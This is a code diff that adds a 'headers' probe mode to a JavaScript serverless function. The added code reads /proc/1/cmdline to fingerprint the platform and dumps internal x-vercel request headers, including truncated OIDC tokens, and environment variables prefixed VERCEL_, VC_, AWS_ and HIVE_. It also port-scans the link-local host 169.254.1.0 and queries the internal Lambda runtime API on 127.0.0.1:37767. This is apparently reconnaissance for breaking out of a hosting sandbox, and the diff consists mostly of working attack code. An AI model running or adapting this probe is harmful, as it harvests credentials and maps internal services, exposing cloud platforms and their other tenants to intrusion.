@@ -1181,6 +1181,95 @@ finally:
     } catch(e) { results.cw.pid1_net_err = e.message; }
   }
 
+  if (mode === 'headers') {
+    // Extract ALL platform-injected internal headers from the request
+    results.headers = {};
+    try {
+      const pid1 = fs.readFileSync('/proc/1/cmdline', 'utf8').replace(/\0/g, ' ');
+      results.headers.infra = pid1.includes('child_wrapper') ? 'fluid_compute' : 'lambda';
+    } catch {}
+
+    // Dump all x-vercel-* headers
+    const vercelHeaders = {};
+    for (const [k, v] of Object.entries(req.headers)) {
+      if (k.startsWith('x-vercel') || k.startsWith('x-invocation') || k.startsWith('x-forwarded')) {
+        vercelHeaders[k] = typeof v === 'string' ? v.substring(0, 500) : v;
+      }
+    }
+    results.headers.vercel_headers = vercelHeaders;
+
+    // Specifically look for SC (suspense cache) headers
+    results.headers.sc_headers = req.headers['x-vercel-sc-headers'] || 'NOT_PRESENT';
+    results.headers.sc_host = req.headers['x-vercel-sc-host'] || 'NOT_PRESENT';
+    results.headers.sc_basepath = req.headers['x-vercel-sc-basepath'] || 'NOT_PRESENT';
+    results.headers.sc_protocol = req.headers['x-vercel-sc-protocol'] || 'NOT_PRESENT';
+    results.headers.sc_no_leak = req.headers['x-vercel-sc-no-header-leak'] || 'NOT_PRESENT';
+
+    // OIDC tokens
+    results.headers.oidc_token = req.headers['x-vercel-oidc-token'] ? req.headers['x-vercel-oidc-token'].substring(0, 100) + '...' : 'NOT_PRESENT';
+    results.headers.oidc_passport = req.headers['x-vercel-oidc-passport-token'] ? req.headers['x-vercel-oidc-passport-token'].substring(0, 100) + '...' : 'NOT_PRESENT';
+
+    // Check env for strip setting
+    results.headers.strip_sensitive = process.env.VERCEL_STRIP_SENSITIVE_HEADERS || 'NOT_SET';
+    results.headers.edge_on_node = process.env.VC_EDGE_ON_NODE || 'NOT_SET';
+
+    // All env vars starting with VERCEL_ or VC_
+    const envVars = {};
+    for (const [k, v] of Object.entries(process.env)) {
+      if (k.startsWith('VERCEL_') || k.startsWith('VC_') || k.startsWith('AWS_') || k.startsWith('HIVE_')) {
+        envVars[k] = typeof v === 'string' ? v.substring(0, 200) : v;
+      }
+    }
+    results.headers.env = envVars;
+
+    // Probe 169.254.1.0 (host link-local)
+    const net = require('net');
+    const hostProbe = {};
+    const probePorts = [80, 443, 8080, 9090, 2049, 4243, 10250];
+    for (const port of probePorts) {
+      try {
+        const connected = await new Promise((resolve) => {
+          const sock = net.createConnection({ host: '169.254.1.0', port, timeout: 2000 });
+          sock.on('connect', () => { sock.destroy(); resolve('OPEN'); });
+          sock.on('timeout', () => { sock.destroy(); resolve('TIMEOUT'); });
+          sock.on('error', (e) => { resolve(e.code || e.message); });
+        });
+        hostProbe[port] = connected;
+      } catch(e) { hostProbe[port] = e.message; }
+    }
+    results.headers.host_probe = hostProbe;
+
+    // Probe internal runtime API on 127.0.0.1:37767
+    try {
+      const runtimeResp = await new Promise((resolve) => {
+        const http = require('http');
+        const r = http.get('http://127.0.0.1:37767/', { timeout: 2000 }, (resp) => {
+          let data = '';
+          resp.on('data', c => data += c);
+          resp.on('end', () => resolve({ status: resp.statusCode, headers: resp.headers, body: data.substring(0, 500) }));
+        });
+        r.on('error', (e) => resolve({ error: e.message }));
+        r.on('timeout', () => { r.destroy(); resolve({ error: 'TIMEOUT' }); });
+      });
+      results.headers.runtime_api = runtimeResp;
+    } catch(e) { results.headers.runtime_api_err = e.message; }
+
+    // Also try common Lambda API paths
+    try {
+      const lambdaResp = await new Promise((resolve) => {
+        const http = require('http');
+        const r = http.get('http://127.0.0.1:37767/2018-06-01/runtime/invocation/next', { timeout: 2000 }, (resp) => {
+          let data = '';
+          resp.on('data', c => data += c);
+          resp.on('end', () => resolve({ status: resp.statusCode, headers: resp.headers, body: data.substring(0, 500) }));
+        });
+        r.on('error', (e) => resolve({ error: e.message }));
+        r.on('timeout', () => { r.destroy(); resolve({ error: 'TIMEOUT' }); });
+      });
+      results.headers.lambda_api = lambdaResp;
+    } catch(e) { results.headers.lambda_api_err = e.message; }
+  }
+
   if (mode === 'preload') {
     results.preload = {};
     // Test 1: Check filesystem writability
